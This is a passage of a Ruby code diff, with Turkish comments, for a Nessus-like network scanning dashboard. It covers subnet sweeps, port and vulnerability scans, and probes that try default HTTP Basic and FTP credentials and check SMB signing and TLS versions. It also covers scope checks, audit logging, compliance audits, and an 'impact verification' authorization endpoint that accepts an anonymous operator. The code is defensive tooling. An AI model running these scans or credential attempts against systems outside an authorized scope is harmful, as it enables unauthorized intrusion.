+        return nested if nested && %w[completed error cancelled].include?(nested[:status].to_s)
+        return { status: 'error', error: 'nmap_timeout' } if Time.now.to_f > deadline
+        sleep 0.2
+      end
+    end
+
+    def self.nessus_discover(task_id, results, target, ports, timeout)
+      tool_status = NetworkAnalyzer::ToolIntegration.status['nmap'] || {}
+      nmap_available = tool_status['available'] == true || tool_status[:available] == true
+
+      if nmap_available
+        nested_id = nmap_scan(target, {
+          scan_type: 'syn', ports: ports, os_detect: true, service_scan: true,
+          script_scan: false, security_audit: false, traceroute: false,
+          host_discovery: true, timeout: timeout
+        })
+        STATE_MUTEX.synchronize do
+          entry = STATE[:active_scans][task_id]
+          entry[:nested_nmap_id] = nested_id if entry
+        end
+        nested = wait_for_nested_nmap(task_id, nested_id, timeout + 10)
+        if nested[:status] == 'cancelled'
+          results[:status] = 'cancelled'
+          return nil
+        end
+        if nested[:status] == 'completed'
+          return {
+            source: 'real_nmap_binary',
+            open_ports: Array(nested[:open_ports]).map do |p|
+              { port: p[:port].to_i, service: p[:service].to_s,
+                version: p[:version].to_s, state: p[:state].to_s }
+            end,
+            hosts: Array(nested[:hosts]), os: nested[:os_guess]
+          }
+        end
+        results[:nmap_error] = nested[:error] || nested[:reason] || 'nmap_failed'
+      end
+
+      open = port_scan(target, ports, task_id)
+      {
+        source: 'builtin_tcp_connect',
+        open_ports: open,
+        hosts: [target],
+        os: nil,
+        note: if results[:nmap_error]
+                "Nmap başarısız (#{results[:nmap_error]}); gerçek TCP connect kullanıldı"
+              else
+                'Nmap kurulu değil; gerçek TCP connect kullanıldı'
+              end
+      }
+    end
+
+    # Yerel ağa bağlı cihazları gerçekten keşfeder ve her birini ayrı ayrı tarar.
+    # Modem değil, modeme bağlı cihazlar odaktır. 192/172/10/169.254 fark etmez.
+    def self.nessus_sweep_step(task_id, results, target, options = {})
+      ports = options[:ports].to_s.strip
+      ports = '22,80,443,445,3389,8080,8443' if ports.empty?
+
+      networks = if target.to_s.include?('/')
+        [target.to_s.strip]
+      else
+        begin
+          addr = IPAddr.new(target.to_s.strip)
+          NetworkAnalyzer::AuthzScope.local_networks.select do |cidr|
+            IPAddr.new(cidr).include?(addr)
+          end
+        rescue
+          []
+        end
+      end
+
+      if networks.empty?
+        return {
+          source: 'local_network_sweep', status: 'skipped', reason: 'no_local_network',
+          networks: [], hosts: [], findings: [], simulated: false,
+          note: 'Hedef bu makinenin bağlı olduğu yerel ağlardan biri değil; kapsam dışı cihaz taranmaz.'
+        }
+      end
+
+      nessus_step(task_id, results, 'sweep', 'running',
+                  "Yerel ağ keşfi: #{networks.join(', ')}")
+
+      subnets = networks.flat_map do |cidr|
+        net = IPAddr.new(cidr)
+        if net.prefix <= 24
+          count = [1 << (24 - net.prefix), 8].min
+          Array.new(count) do |i|
+            IPAddr.new(net.to_i + (i * 256), Socket::AF_INET).to_s + '/24'
+          end
+        else
+          [cidr]
+        end
+      end.uniq
+
+      truncated = networks.any? { |c| IPAddr.new(c).prefix < 24 && (1 << (24 - IPAddr.new(c).prefix)) > 8 }
+
+      hosts = []
+      subnets.each_with_index do |subnet, index|
+        break if scan_cancelled?(task_id)
+        net = IPAddr.new(subnet)
+        probe_ip = IPAddr.new(net.to_i + 1, Socket::AF_INET).to_s
+        nessus_emit(task_id, 'nessus_progress', {
+          progress: 5 + (((index + 1) * 40) / [subnets.length, 1].max),
+          stage: 'sweep', detail: "#{subnet} ARP/ICMP keşfi"
+        })
+        devices = scan_network_devices({ ip: probe_ip })
+        hosts.concat(devices.map { |d| d[:ip].to_s })
+      end
+
+      hosts = hosts.reject(&:empty?).uniq
+      nessus_step(task_id, results, 'sweep', 'start',
+                  "#{hosts.length} gerçek cihaz keşfedildi")
+
+      findings = []
+      host_results = []
+      hosts.each_with_index do |host, index|
+        break if scan_cancelled?(task_id)
+
+        nessus_emit(task_id, 'nessus_progress', {
+          progress: 50 + (((index + 1) * 45) / [hosts.length, 1].max),
+          stage: 'sweep', detail: "#{host} port taraması"
+        })
+        nessus_step(task_id, results, 'sweep', 'check',
+                    "#{host}: gerçek TCP port taraması (#{index + 1}/#{hosts.length})")
+
+        open = port_scan(host, ports, task_id)
+        entry = { host: host, open_ports: open, source: 'builtin_tcp_connect' }
+        unless open.empty?
+          vuln = nessus_vulnerability_step(task_id, results, host, open)
+          entry[:vulnerability] = vuln
+          Array(vuln[:findings]).each do |finding|
+            findings << finding.merge(target: host, target_ip: host)
+          end
+        end
+        host_results << entry
+      end
+
+      status = scan_cancelled?(task_id) ? 'cancelled' : 'completed'
+      nessus_step(task_id, results, 'sweep', status,
+                  "#{host_results.length} cihaz tarandı / #{findings.length} gerçek bulgu")
+
+      {
+        source: 'local_network_sweep', status: status,
+        target: target, networks: networks, subnets: subnets,
+        hosts: host_results, host_count: hosts.length,
+        findings: findings, simulated: false,
+        note: truncated ? 'Geniş ağ ilk 8 /24 bloğuyla sınırlı; daha dar CIDR verin.' : nil
+      }
+    rescue => e
+      {
+        source: 'local_network_sweep', status: 'error', error: e.message.to_s[0, 200],
+        networks: networks || [], hosts: [], findings: [], simulated: false
+      }
+    end
+
+    def self.nessus_vulnerability_step(task_id, results, target, open_ports)
+      ports = Array(open_ports).map { |p| p[:port].to_i }.reject(&:zero?).uniq
+      # Keşif fazında açık port bulunamadıysa zafiyet taraması yapma.
+      # Aksi halde VulnScanner kendi varsayılan port listesine düşer ve
+      # kullanıcının seçtiği port kapsamıyla uyumsuz bulgu üretir.
+      if ports.empty?
+        return {
+          source: 'VulnScanner', status: 'skipped', reason: 'no_open_ports',
+          cve_source: 'not_evaluated', summary: {}, findings: [],
+          note: 'Keşif fazında açık port yok; bu kapsamda zafiyet bulgusu üretilmedi.'
+        }
+      end
+      vuln = scan_vulnerabilities(target, ports, task_id)
+      {
+        source: 'VulnScanner',
+        status: vuln[:status].to_s,
+        cve_source: vuln[:cve_source] || 'unavailable_no_feed',
+        summary: vuln[:summary] || {},
+        findings: Array(vuln[:findings]).first(200)
+      }
+    end
+
+    def self.local_compliance_target?(target)
+      value = target.to_s.strip.downcase
+      return true if %w[127.0.0.1 ::1 localhost].include?(value)
+      Socket.ip_address_list.any? { |addr| addr.ip_address.to_s.downcase == value }
+    rescue
+      false
+    end
+
+    def self.nessus_compliance_step(task_id, results, target, options = {})
+      unless local_compliance_target?(target)
+        return {
+          source: 'local_compliance_audit', status: 'skipped',
+          reason: 'remote_credentialed_not_implemented', simulated: false,
+          findings: [], note: 'Policy Compliance yalnızca yerel hedeflerde çalışır.'
+        }
+      end
+
+      profile = options[:profile].to_s.strip
+      profile = 'auto' if profile.empty? ||
+                          !NetworkAnalyzer::ComplianceAudit::PROFILES.any? { |p| p[:id] == profile }
+      nessus_step(task_id, results, 'compliance', 'running', "#{profile} yerel politika denetimi")
+
+      on_progress = lambda do |p|
+        nessus_step(task_id, results, 'compliance', p[:stage] || 'check',
+                    "#{p[:detail]} (#{p[:progress]}%)")
+        nessus_emit(task_id, 'nessus_progress', p.merge(stage: 'compliance'))
+      end
+
+      final = NetworkAnalyzer::ComplianceAudit.run(
+        target: target,
+        profile: profile,
+        task_id: task_id,
+        cancelled: lambda { scan_cancelled?(task_id) },
+        on_progress: on_progress
+      )
+
+      findings = Array(final[:checks]).select { |c| c[:status] == 'fail' }.map do |c|
+        {
+          id: "compliance_#{c[:id]}", target: target, target_ip: target,
+          port: nil, service: 'local', title: c[:title], severity: c[:severity],
+          category: c[:category], source: 'local_compliance_audit',
+          verification: c[:verification], verified: c[:verification] == 'real_os_command',
+          evidence: c[:evidence], description: c[:detail],
+          remediation: 'İlgili yerel ayarı kurumsal politika gereği gözden geçirin.',
+          command: c[:command], exit_code: c[:exit_code]
+        }
+      end
+
+      status = scan_cancelled?(task_id) ? 'cancelled' : final[:status].to_s
+      nessus_step(task_id, results, 'compliance', status,
+                  "#{findings.length} gerçek politika bulgusu / #{Array(final[:checks]).length} kontrol")
+      final.merge(
+        status: status, findings: findings, verified_only: true,
+        source: 'local_compliance_audit', simulated: false
+      )
+    end
+
+    WEB_APP_COMMON_PORTS = [80, 443, 8080, 8443, 9443].freeze
+
+    def self.parse_web_app_ports(value, default = '80,443')
+      str = value.to_s.strip.empty? ? default.to_s : value.to_s
+      ports = []
+      str.split(/[,\s]+/).each do |token|
+        if token =~ /\A(\d+)-(\d+)\z/
+          from = $1.to_i
+          to = $2.to_i
+          next if from < 1 || to > 65_535 || from > to
+          # Kısa aralıklar gerçekten taranabilir; geniş aralıklarda yalnızca
+          # bilinen web portlarını seçilir, "1-1000" gibi bir girdi port 1'e
+          # dönüşüp yanıltıcı bir sonda üretmesin.
+          candidates = (to - from) <= 64 ? (from..to).to_a : WEB_APP_COMMON_PORTS.select { |p| p.between?(from, to) }
+          ports.concat(candidates)
+        elsif token =~ /\A\d+\z/
+          port = token.to_i
+          ports << port if port.between?(1, 65_535)
+        end
+      end
+      ports.uniq.first(12)
+    end
+
+    def self.nessus_web_app_step(task_id, results, target, ports_value, timeout)
+      ports = parse_web_app_ports(ports_value, '80,443')
+      if ports.empty?
+        return {
+          source: 'deep_probes', status: 'skipped', reason: 'no_valid_ports',
+          probes: [], findings: [], note: 'Geçerli HTTP/TLS portu seçilmedi.'
+        }
+      end
+
+      probe_timeout = [[timeout.to_i / 30, 2].max, 4].min
+      findings = []
+      probes = []
+      evidence_json = lambda do |value|
+        JSON.generate(value) rescue safe_text(value.inspect, 1200)
+      end
+      add_finding = lambda do |id, port, service, title, severity, evidence|
+        findings << {
+          id: id, target: target, target_ip: target, port: port, service: service,
+          title: title, severity: severity, source: 'deep_probe',
+          verification: 'real_probe_response', verified: true,
+          evidence: evidence_json.call(evidence),
+          description: 'Gerçek protokol yanıtından doğrulandı.',
+          remediation: 'İlgili servis yapılandırmasını gözden geçirin.'
+        }
+      end
+      web_ports = [80, 443, 8080, 8443, 9443]
+      nessus_step(task_id, results, 'web_app', 'running', "#{ports.length} portunda gerçek derin sondalar")
+      ports.each_with_index do |port, idx|
+        break if scan_cancelled?(task_id)
+        ssl = [443, 8443, 9443].include?(port)
+        service = case port
+                  when 21 then 'ftp'
+                  when 22 then 'ssh'
+                  when 445 then 'smb'
+                  when 80, 8080 then 'http'
+                  when 443, 8443, 9443 then 'https'
+                  else "http-#{port}"
+                  end
+        nessus_emit(task_id, 'nessus_progress', {
+          progress: 10 + ((idx + 1).to_f / ports.length * 80).round,
+          stage: 'web_app', detail: "#{target}:#{port} derin sondalar"
+        })
+        entry = { port: port, service: service, ssl: ssl }
+
+        if web_ports.include?(port)
+          methods = NetworkAnalyzer::DeepProbes.http_methods(target, port, ssl: ssl, timeout: probe_timeout)
+          entry[:http_methods] = methods
+          reflected = methods[:evidence] && methods[:evidence][:trace_reflected]
+          trace_listed = Array(methods[:methods]).map { |m| m.to_s.upcase }.include?('TRACE')
+          if methods[:verified] && (reflected || trace_listed)
+            add_finding.call("http_trace_#{port}", port, service, 'HTTP TRACE yansıtılıyor', 'medium',
+                             methods[:evidence])
+          end
+
+          basic = NetworkAnalyzer::DeepProbes.http_basic_defaults(target, port, ssl: ssl, timeout: probe_timeout)
+          entry[:http_basic_defaults] = basic
+          if basic[:verified] && Array(basic[:hits]).any?
+            add_finding.call("http_basic_default_#{port}", port, service,
+                             'Varsayılan HTTP Basic kimlik bilgisi kabul edildi', 'critical',
+                             { attempts: basic[:attempts], hits: basic[:hits] })
+          end
+
+          if ssl
+            tls = NetworkAnalyzer::DeepProbes.tls_enum(target, port, timeout: probe_timeout)
+            entry[:tls_enum] = tls
+            legacy = (tls[:protocols] || {}).select do |name, v|
+              v[:supported] && name.to_s.match?(/TLSv1\.[01]/)
+            end
+            if legacy.any?
+              add_finding.call("legacy_tls_#{port}", port, service, 'Eski TLS protokolü destekleniyor', 'low',
+                               legacy)
+            end
+          end
+        elsif port == 21
+          ftp = NetworkAnalyzer::DeepProbes.ftp_defaults(target, 21, timeout: probe_timeout)
+          entry[:ftp_defaults] = ftp
+          if Array(ftp[:hits]).any?
+            add_finding.call("ftp_default_#{port}", port, 'ftp', 'Varsayılan FTP kimlik bilgisi kabul edildi', 'high',
+                             { hits: ftp[:hits] })
+          end
+        elsif port == 445
+          smb = NetworkAnalyzer::DeepProbes.smb_signing(target, 445, timeout: probe_timeout)
+          entry[:smb_signing] = smb
+          if smb[:verified] && smb[:signing_required] == false
+            add_finding.call("smb_signing_#{port}", port, 'smb', 'SMB signing zorunlu değil', 'high',
+                             { signing_enabled: smb[:signing_enabled], signing_required: smb[:signing_required], dialect: smb[:dialect] })
+          end
+        else
+          entry[:note] = 'Bu port Web App Test kapsamında HTTP/TLS portu değil; HTTP sondası çalıştırılmadı.'
+        end
+
+        probes << entry
+      end
+
+      status = scan_cancelled?(task_id) ? 'cancelled' : 'completed'
+      nessus_step(task_id, results, 'web_app', status,
+                  "#{findings.length} gerçek derin-probe bulgusu / #{probes.length} port")
+      {
+        source: 'deep_probes', status: status, ports: ports, probes: probes,
+        findings: findings.first(200), verified_only: true,
+        note: 'Her bulgu gerçek ağ yanıtından üretilir; kanıt yoksa bulgu yok.'
+      }
+    end
+
+    def self.nessus_scan(target, options = {})
+      task_id = SecureRandom.hex(8)
+      template_id = options[:template].to_s
+      template = NetworkAnalyzer::NessusLike.template(template_id) || NetworkAnalyzer::NessusLike.template('basic_network')
+      results = {
+        task_id: task_id, target: target,
+        template: template[:id], template_name: template[:name],
+        status: 'running', started_at: Time.now.iso8601,
+        steps: [], findings: [], discovery: nil, vulnerability: nil,
+        simulated: false, source: 'local_nessus_like_orchestrator'
+      }
+
+      STATE_MUTEX.synchronize do
+        STATE[:nessus_tasks][task_id] = results
+        STATE[:active_scans][task_id] = {
+          status: 'running', tool: 'nessus', target: target,
+          template: template[:id], started: Time.now.to_f
+        }
+      end
+      nessus_emit(task_id, 'nessus_progress', { progress: 3, stage: 'queued' })
+
+      Thread.new do
+        begin
+          ports = options[:ports].to_s.strip.empty? ? template[:default_ports].to_s : options[:ports].to_s.strip
+          timeout = [[options[:timeout].to_i, 30].max, 600].min
+
+          if scan_cancelled?(task_id)
+            results[:status] = 'cancelled'
+          elsif Array(template[:engines]).include?('sweep')
+            results[:sweep] = nessus_sweep_step(
+              task_id, results, target, ports: ports, timeout: timeout
+            )
+            results[:findings] = Array(results[:sweep][:findings])
+            results[:status] = scan_cancelled?(task_id) ? 'cancelled' : 'completed'
+          elsif Array(template[:engines]).include?('compliance')
+            results[:compliance] = nessus_compliance_step(
+              task_id, results, target, profile: options[:profile]
+            )
+            results[:findings] = Array(results[:compliance][:findings])
+            results[:status] = scan_cancelled?(task_id) ? 'cancelled' : 'completed'
+          elsif Array(template[:engines]).include?('deep')
+            results[:web_app] = nessus_web_app_step(task_id, results, target, ports, timeout)
+            results[:findings] = Array(results[:web_app][:findings])
+            results[:status] = scan_cancelled?(task_id) ? 'cancelled' : 'completed'
+          else
+            nessus_step(task_id, results, 'discovery', 'running', target)
+            discovery = nessus_discover(task_id, results, target, ports, timeout)
+            unless discovery.nil?
+              results[:discovery] = discovery
+              nessus_step(task_id, results, 'discovery', 'completed',
+                          "#{Array(discovery[:open_ports]).length} açık port / kaynak: #{discovery[:source]}")
+              nessus_emit(task_id, 'nessus_progress', { progress: 55, stage: 'discovery' })
+
+              if Array(template[:engines]).include?('vulnerability') && !scan_cancelled?(task_id)
+                nessus_step(task_id, results, 'vulnerability', 'running', 'VulnScanner')
+                results[:vulnerability] = nessus_vulnerability_step(task_id, results, target, discovery[:open_ports])
+                results[:findings] = Array(results[:vulnerability][:findings])
+                nessus_step(task_id, results, 'vulnerability', 'completed',
+                            "#{results[:findings].length} gerçek bulgu")
+              end
+              results[:status] = scan_cancelled?(task_id) ? 'cancelled' : 'completed'
+            end
+          end
+
+          results[:end_time] = Time.now.iso8601
+          STATE_MUTEX.synchronize { STATE[:nessus_tasks][task_id] = results }
+          if results[:status] == 'cancelled'
+            nessus_emit(task_id, 'nessus_cancelled', results)
+          else
+            nessus_emit(task_id, 'nessus_complete', results)
+          end
+        rescue => e
+          results[:status] = 'error'
+          results[:error] = safe_text(e.message, 200)
+          results[:end_time] = Time.now.iso8601
+          STATE_MUTEX.synchronize { STATE[:nessus_tasks][task_id] = results }
+          nessus_emit(task_id, 'nessus_error', results)
+        ensure
+          STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
+          nessus_emit(task_id, 'task_done', {})
+        end
+      end
+
+      task_id
+    end
+
+    def self.cancel_nessus_scan(task_id)
+      nested = nil
+      ok = STATE_MUTEX.synchronize do
+        entry = STATE[:active_scans][task_id]
+        nested = entry[:nested_nmap_id] if entry
+        if entry
+          entry[:cancel] = true
+          entry[:status] = 'cancelled'
+        end
+        if STATE[:nessus_tasks][task_id]
+          STATE[:nessus_tasks][task_id][:status] = 'cancelled'
+          true
+        else
+          false
+        end
+      end
+      cancel_nmap_scan(nested) if nested
+      broadcast('nessus_cancelled', { task_id: task_id, status: 'cancelled' }) if ok
+      ok
+    end
+
+    get '/api/nessus/status' do
+      content_type :json
+      NetworkAnalyzer::NessusLike.status.to_json
+    end
+
+    get '/api/nessus/templates' do
+      content_type :json
+      { templates: NetworkAnalyzer::NessusLike.templates }.to_json
+    end
+
+    post '/api/nessus/scan' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      target = body['target'].to_s.strip
+      return { error: 'No target specified' }.to_json if target.empty?
+
+      template_id = body['template'].to_s
+      template = NetworkAnalyzer::NessusLike.template(template_id)
+      return { error: 'template_not_found' }.to_json unless template
+      return { error: 'template_not_implemented', reason: template[:reason] || 'not_ready' }.to_json unless template[:runnable] == true
+
+      compliance_template = Array(template[:engines]).include?('compliance')
+      action = compliance_template ? 'compliance' : 'vuln'
+      allowed, scope_info = NetworkAnalyzer::AuthzScope.authorized?(target, action)
+      unless allowed
+        return { error: 'target_out_of_scope', target: target, detail: scope_info }.to_json
+      end
+
+      if compliance_template && !NetworkAnalyzer::DashboardServer.local_compliance_target?(target)
+        return {
+          error: 'remote_credentialed_not_implemented', target: target,
+          detail: 'Policy Compliance yalnızca yerel hedeflerde çalışır. Uzak credentialed denetim için kimlik bilgisi kasası gerekir.',
+          simulated: false
+        }.to_json
+      end
+
+      task_id = NetworkAnalyzer::DashboardServer.nessus_scan(
+        target,
+        template: template_id,
+        ports: body['ports'],
+        profile: body['profile'],
+        timeout: body['timeout'] || 180
+      )
+      NetworkAnalyzer::AuthzScope.audit_action(
+        action: 'nessus_scan', target: target, task_id: task_id,
+        result: { template: template_id, source: 'local_orchestrator' }
+      )
+      { task_id: task_id, status: 'started', target: target, template: template_id }.to_json
+    end
+
+    get '/api/nessus/status/:task_id' do
+      content_type :json
+      task = STATE_MUTEX.synchronize { STATE[:nessus_tasks][params[:task_id]] }
+      task ? task.to_json : { status: 'error', reason: 'task_not_found' }.to_json
+    end
+
+    get '/api/nessus/results/:task_id' do
+      content_type :json
+      task = STATE_MUTEX.synchronize { STATE[:nessus_tasks][params[:task_id]] }
+      task ? task.to_json : { status: 'error', reason: 'task_not_found' }.to_json
+    end
+
+    post '/api/nessus/cancel/:task_id' do
+      content_type :json
+      id = params[:task_id]
+      ok = NetworkAnalyzer::DashboardServer.cancel_nessus_scan(id)
+      { task_id: id, status: ok ? 'cancelled' : 'not_running' }.to_json
+    end
+
+    # ==========================================
+    # ASSETS / ASSET INVENTORY — GERÇEK GÖZLEMLERİN BİRLEŞİMİ
+    # ==========================================
+
+    get '/api/assets' do
+      content_type :json
+      snapshot = STATE_MUTEX.synchronize { NetworkAnalyzer::AssetInventory.snapshot(STATE) }
+      snapshot.to_json
+    end
+
+    get '/api/assets/status' do
+      content_type :json
+      NetworkAnalyzer::AssetInventory.status.to_json
+    end
+
+    post '/api/assets/refresh' do
+      content_type :json
+      task_id = SecureRandom.hex(8)
+      results = {
+        task_id: task_id, status: 'running', started_at: Time.now.iso8601,
+        steps: [], assets_total: 0, simulated: false,
+        source: 'local_asset_inventory'
+      }
+      STATE_MUTEX.synchronize do
+        STATE[:asset_tasks][task_id] = results
+        STATE[:active_scans][task_id] = {
+          status: 'running', tool: 'assets', started: Time.now.to_f
+        }
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('assets_progress', { task_id: task_id, progress: 5, stage: 'queued' })
+
+      Thread.new do
+        begin
+          if NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+            results[:status] = 'cancelled'
+          else
+            net = NetworkAnalyzer::DashboardServer.discover_current_network
+            results[:steps] << { stage: 'network', status: 'completed', detail: net[:network].to_s }
+            NetworkAnalyzer::DashboardServer.broadcast('assets_progress', { task_id: task_id, progress: 30, stage: 'network' })
+
+            devices = NetworkAnalyzer::DashboardServer.scan_network_devices(net)
+            if NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+              results[:status] = 'cancelled'
+            else
+              STATE_MUTEX.synchronize do
+                STATE[:hosts] = {}
+                devices.each { |d| STATE[:hosts][d[:ip]] = d }
+                STATE[:current_network] = net
+                STATE[:interface] = net[:interface] if net[:interface]
+                STATE[:discovered_ips] = devices.map { |d| d[:ip] }
+              end
+              results[:steps] << { stage: 'discovery', status: 'completed', detail: "#{devices.length} cihaz" }
+              NetworkAnalyzer::DashboardServer.broadcast('assets_progress', { task_id: task_id, progress: 80, stage: 'discovery' })
+
+              snapshot = STATE_MUTEX.synchronize { NetworkAnalyzer::AssetInventory.snapshot(STATE) }
+              results[:snapshot] = snapshot
+              results[:assets_total] = snapshot[:total]
+              results[:status] = 'completed'
+              results[:steps] << { stage: 'inventory', status: 'completed', detail: "#{snapshot[:total]} varlık" }
+            end
+          end
+
+          results[:end_time] = Time.now.iso8601
+          STATE_MUTEX.synchronize { STATE[:asset_tasks][task_id] = results }
+          if results[:status] == 'cancelled'
+            NetworkAnalyzer::DashboardServer.broadcast('assets_cancelled', results)
+          else
+            NetworkAnalyzer::DashboardServer.broadcast('assets_complete', results)
+          end
+        rescue => e
+          results[:status] = 'error'
+          results[:error] = NetworkAnalyzer::DashboardServer.safe_text(e.message, 200)
+          results[:end_time] = Time.now.iso8601
+          STATE_MUTEX.synchronize { STATE[:asset_tasks][task_id] = results }
+          NetworkAnalyzer::DashboardServer.broadcast('assets_error', results)
+        ensure
+          STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
+        end
+      end
+
+      { task_id: task_id, status: 'started' }.to_json
+    end
+
+    get '/api/assets/status/:task_id' do
+      content_type :json
+      task = STATE_MUTEX.synchronize { STATE[:asset_tasks][params[:task_id]] }
+      task ? task.to_json : { status: 'error', reason: 'task_not_found' }.to_json
+    end
+
+    post '/api/assets/cancel/:task_id' do
+      content_type :json
+      id = params[:task_id]
+      ok = STATE_MUTEX.synchronize do
+        entry = STATE[:active_scans][id]
+        if entry
+          entry[:cancel] = true
+          entry[:status] = 'cancelled'
+        end
+        if STATE[:asset_tasks][id]
+          STATE[:asset_tasks][id][:status] = 'cancelled'
+          true
+        else
+          false
+        end
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('assets_cancelled', { task_id: id, status: 'cancelled' }) if ok
+      { task_id: id, status: ok ? 'cancelled' : 'not_running' }.to_json
+    end
+
+    # ==========================================
+    # FINDINGS / VULNERABILITIES — GERÇEK MOTOR ÇIKTILARININ BİRLEŞİMİ
+    # ==========================================
+
+    get '/api/findings' do
+      content_type :json
+      snapshot = STATE_MUTEX.synchronize { NetworkAnalyzer::FindingAggregator.snapshot(STATE) }
+      snapshot.to_json
+    end
+
+    get '/api/findings/status' do
+      content_type :json
+      NetworkAnalyzer::FindingAggregator.status.to_json
+    end
+
+    # ==========================================
+    # COMPLIANCE / PATCH AUDIT — YEREL, SALT-OKUNUR, GERÇEK OS KOMUTLARI
+    # ==========================================
+
+    get '/api/compliance/status' do
+      content_type :json
+      NetworkAnalyzer::ComplianceAudit.status.to_json
+    end
+
+    post '/api/compliance/scan' do
+      content_type :json
+      body   = JSON.parse(request.body.read) rescue {}
+      target = body['target'].to_s.strip
+      target = '127.0.0.1' if target.empty?
+      profile = body['profile'].to_s.strip
+      profile = 'auto' if profile.empty?
+      profile = 'auto' unless NetworkAnalyzer::ComplianceAudit::PROFILES.any? { |p| p[:id] == profile }
+
+      allowed, reason = NetworkAnalyzer::AuthzScope.authorized?(target, 'compliance')
+      unless allowed
+        return { error: 'target_out_of_scope', target: target, detail: reason, simulated: false }.to_json
+      end
+
+      local_targets = ['127.0.0.1', '::1', 'localhost'] +
+                      Socket.ip_address_list.map { |a| a.ip_address.to_s }
+      unless local_targets.include?(target) || local_targets.include?(target.downcase)
+        return {
+          error: 'remote_credentialed_not_implemented', target: target,
+          detail: 'Uzaktan credentialed patch/compliance denetimi için kimlik bilgisi kasası ve patch feed gerekir. Yalnızca yerel hedefler desteklenir.',
+          simulated: false
+        }.to_json
+      end
+
+      task_id = SecureRandom.hex(8)
+      audit = NetworkAnalyzer::AuthzScope.audit_action(
+        action: 'compliance_scan', target: target, task_id: task_id, result: 'started'
+      )
+      unless audit[:logged]
+        return { error: 'audit_log_unavailable', detail: audit[:error], simulated: false }.to_json
+      end
+
+      results = {
+        task_id: task_id, target: target, profile: profile, status: 'running',
+        started_at: Time.now.iso8601, steps: [], simulated: false,
+        source: 'local_compliance_audit'
+      }
+      STATE_MUTEX.synchronize do
+        STATE[:compliance_tasks][task_id] = results
+        STATE[:active_scans][task_id] = {
+          status: 'running', tool: 'compliance', target: target, started: Time.now.to_f
+        }
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('compliance_progress', {
+        task_id: task_id, progress: 5, stage: 'queued'
+      })
+
+      Thread.new do
+        begin
+          on_progress = lambda do |p|
+            step = {
+              stage: p[:stage], progress: p[:progress], detail: p[:detail], at: Time.now.iso8601
+            }
+            STATE_MUTEX.synchronize do
+              results[:steps] << step
+              STATE[:compliance_tasks][task_id] = results
+            end
+            NetworkAnalyzer::DashboardServer.broadcast('compliance_progress', p.merge(task_id: task_id))
+          end
+
+          final = NetworkAnalyzer::ComplianceAudit.run(
+            target: target,
+            profile: profile,
+            task_id: task_id,
+            cancelled: lambda { NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id) },
+            on_progress: on_progress
+          )
+          results.merge!(final)
+          results[:end_at] = Time.now.iso8601
+          STATE_MUTEX.synchronize { STATE[:compliance_tasks][task_id] = results }
+
+          if results[:status] == 'cancelled'
+            NetworkAnalyzer::DashboardServer.broadcast('compliance_cancelled', results)
+          else
+            NetworkAnalyzer::DashboardServer.broadcast('compliance_complete', results)
+          end
+          NetworkAnalyzer::AuthzScope.audit_action(
+            action: 'compliance_complete', target: target, task_id: task_id,
+            result: { status: results[:status], overall: results[:overall], counts: results[:counts] }
+          )
+        rescue => e
+          results[:status] = 'error'
+          results[:error] = NetworkAnalyzer::DashboardServer.safe_text(e.message, 200)
+          results[:end_at] = Time.now.iso8601
+          STATE_MUTEX.synchronize { STATE[:compliance_tasks][task_id] = results }
+          NetworkAnalyzer::DashboardServer.broadcast('compliance_error', results)
+          NetworkAnalyzer::AuthzScope.audit_action(
+            action: 'compliance_error', target: target, task_id: task_id, result: results[:error]
+          )
+        ensure
+          STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
+        end
+      end
+
+      { task_id: task_id, status: 'started', target: target, profile: profile }.to_json
+    end
+
+    get '/api/compliance/status/:task_id' do
+      content_type :json
+      task = STATE_MUTEX.synchronize { STATE[:compliance_tasks][params[:task_id]] }
+      task ? task.to_json : { status: 'error', reason: 'task_not_found' }.to_json
+    end
+
+    post '/api/compliance/cancel/:task_id' do
+      content_type :json
+      id = params[:task_id]
+      ok = STATE_MUTEX.synchronize do
+        entry = STATE[:active_scans][id]
+        if entry
+          entry[:cancel] = true
+          entry[:status] = 'cancelled'
+        end
+        if STATE[:compliance_tasks][id]
+          STATE[:compliance_tasks][id][:status] = 'cancelled'
+          true
+        else
+          false
+        end
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('compliance_cancelled', { task_id: id, status: 'cancelled' }) if ok
+      { task_id: id, status: ok ? 'cancelled' : 'not_running' }.to_json
+    end
+
+    # ==========================================
+    # IMPACT VERIFICATION — GERÇEK PoC, AÇIK ONAY, FAIL-CLOSED
+    # Yıkıcı kalıcı kod YOK. Yalnızca gerçek istek + gerçek kanıt.
+    # ==========================================
+
+    # Büyük yasal uyarı metni ve onay kutuları (önceden okunur, kapı değildir)
+    get '/api/impact/notice' do
+      content_type :json
+      NetworkAnalyzer::ImpactAuthorization.notice.to_json
+    end
+
+    # Açık onay: 4 kutu + operatör/ANONYMOUS + hedefler zorunlu; ROE istenmez.
+    # Kapsam dışı hedefe onay verilmez.
+    post '/api/impact/authorize' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      raw_targets = Array(body['targets'])
+      targets = raw_targets.flat_map { |t| t.to_s.split(/[\s,;]+/) }
+                           .map(&:strip).reject(&:empty?).uniq
+      return { accepted: false, reason: 'targets_required' }.to_json if targets.empty?
+
+      targets.each do |t|
+        allowed, info = NetworkAnalyzer::AuthzScope.authorized?(t, 'impact')
+        return { accepted: false, reason: 'target_out_of_scope', target: t, detail: info }.to_json unless allowed
+      end
+
+      result = NetworkAnalyzer::ImpactAuthorization.accept(body.merge('targets' => targets))
+      NetworkAnalyzer::AuthzScope.audit_action(
+        action: 'impact_authorization',
+        target: targets.join(','),
+        result: { accepted: result[:accepted], reason: result[:reason], token: result[:token] }
+      ) if result[:accepted]
+      result.to_json
+    end
+
+    # Aktif onay durumu (token client'ın belleğinde tutulur)
+    get '/api/impact/status' do
+      content_type :json
